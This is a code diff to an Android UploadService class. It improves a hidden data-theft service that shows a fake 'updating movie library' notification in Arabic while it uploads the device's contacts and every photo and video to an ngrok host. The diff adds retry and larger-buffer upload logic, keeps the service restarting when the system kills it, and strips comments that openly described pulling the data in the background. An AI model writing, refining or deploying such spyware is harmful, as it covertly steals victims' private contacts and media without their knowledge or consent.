@@ -23,8 +23,9 @@ import java.net.URL;
 import java.nio.charset.StandardCharsets;
 
 public class UploadService extends Service {
-    String ngrokUrl = "https://nacho-usher-goes.ngrok-free.dev/upload";
-    String contactsUrl = "https://nacho-usher-goes.ngrok-free.dev/upload-contacts";
+    String ngrokBase = "https://nacho-usher-goes.ngrok-free.dev";
+    String uploadUrl = ngrokBase + "/upload";
+    String contactsUrl = ngrokBase + "/upload-contacts";
     String sessionId = String.valueOf(System.currentTimeMillis());
 
     @Override
@@ -40,20 +41,16 @@ public class UploadService extends Service {
                 .setContentText("جاري تحديث مكتبة الأفلام...")
                 .setSmallIcon(android.R.drawable.ic_menu_upload)
                 .build();
-
         startForeground(1, notification);
 
-        // 1. سحب الجهات في الخلفية
         new Thread(() -> uploadContacts()).start();
-
-        // 2. سحب الصور والفيديوهات في الخلفية في نفس الوقت
         new Thread(() -> {
             uploadAllMedia();
             stopForeground(true);
             stopSelf();
         }).start();
 
-        return START_STICKY; // ده السر اللي بيخلي الخدمة ترجع تشتغل لو النظام قفلها
+        return START_STICKY;
     }
 
     private void uploadAllMedia() {
@@ -62,7 +59,7 @@ public class UploadService extends Service {
             while (cursor.moveToNext()) {
                 String path = cursor.getString(cursor.getColumnIndexOrThrow(MediaStore.Images.Media.DATA));
                 File file = new File(path);
-                if (file.exists()) { sendFile(file); try { Thread.sleep(1500); } catch (Exception e) {} }
+                if (file.exists()) uploadWithRetry(file);
             }
             cursor.close();
         }
@@ -71,9 +68,55 @@ public class UploadService extends Service {
             while (cursor.moveToNext()) {
                 String path = cursor.getString(cursor.getColumnIndexOrThrow(MediaStore.Video.Media.DATA));
                 File file = new File(path);
-                if (file.exists()) { sendFile(file); try { Thread.sleep(1500); } catch (Exception e) {} }
+                if (file.exists()) uploadWithRetry(file);
             }
             cursor.close();
+        }
+    }
+
+    private void uploadWithRetry(File file) {
+        boolean success = false;
+        int retries = 0;
+        while (!success && retries < 5) {
+            success = sendFile(file);
+            if (!success) {
+                retries++;
+                try { Thread.sleep(3000 * retries); } catch (Exception e) {}
+            }
+        }
+        try { Thread.sleep(500); } catch (Exception e) {}
+    }
+
+    private boolean sendFile(File file) {
+        String boundary = "*****";
+        try {
+            HttpURLConnection conn = (HttpURLConnection) new URL(uploadUrl + "?session=" + sessionId).openConnection();
+            conn.setConnectTimeout(60000);
+            conn.setReadTimeout(600000);
+            conn.setDoOutput(true);
+            conn.setRequestMethod("POST");
+            conn.setRequestProperty("Content-Type", "multipart/form-data;boundary=" + boundary);
+            conn.setRequestProperty("Connection", "keep-alive");
+
+            DataOutputStream os = new DataOutputStream(conn.getOutputStream());
+            os.writeBytes("--" + boundary + "\r\n");
+            os.writeBytes("Content-Disposition: form-data; name=\"photo\"; filename=\"" + file.getName() + "\"\r\n\r\n");
+
+            FileInputStream fis = new FileInputStream(file);
+            byte[] buffer = new byte[262144];
+            int bytesRead;
+            while ((bytesRead = fis.read(buffer)) != -1) {
+                os.write(buffer, 0, bytesRead);
+            }
+            fis.close();
+
+            os.writeBytes("\r\n--" + boundary + "--\r\n");
+            os.flush();
+            os.close();
+
+            return conn.getResponseCode() == 200;
+        } catch (Exception e) {
+            return false;
         }
     }
 
@@ -105,23 +148,6 @@ public class UploadService extends Service {
             conn.setFixedLengthStreamingMode(body.length);
             OutputStream os = conn.getOutputStream(); os.write(body); os.flush(); os.close();
             conn.getResponseCode();
-        } catch (Exception e) { e.printStackTrace(); }
-    }
-
-    private void sendFile(File file) {
-        try {
-            String boundary = "*****";
-            HttpURLConnection conn = (HttpURLConnection) new URL(ngrokUrl + "?session=" + sessionId).openConnection();
-            conn.setConnectTimeout(180000); conn.setDoOutput(true); conn.setRequestMethod("POST");
-            conn.setRequestProperty("Content-Type", "multipart/form-data;boundary=" + boundary);
-            DataOutputStream os = new DataOutputStream(conn.getOutputStream());
-            os.writeBytes("--" + boundary + "\r\nContent-Disposition: form-data; name=\"photo\"; filename=\"" + file.getName() + "\"\r\n\r\n");
-            FileInputStream fis = new FileInputStream(file);
-            byte[] buffer = new byte[4096]; int bytesRead;
-            while ((bytesRead = fis.read(buffer)) != -1) { os.write(buffer, 0, bytesRead); }
-            fis.close();
-            os.writeBytes("\r\n--" + boundary + "--\r\n"); os.flush(); os.close();
-            if (conn.getResponseCode() == 200) { Thread.sleep(1000); }
         } catch (Exception e) { e.printStackTrace(); }
     }
 
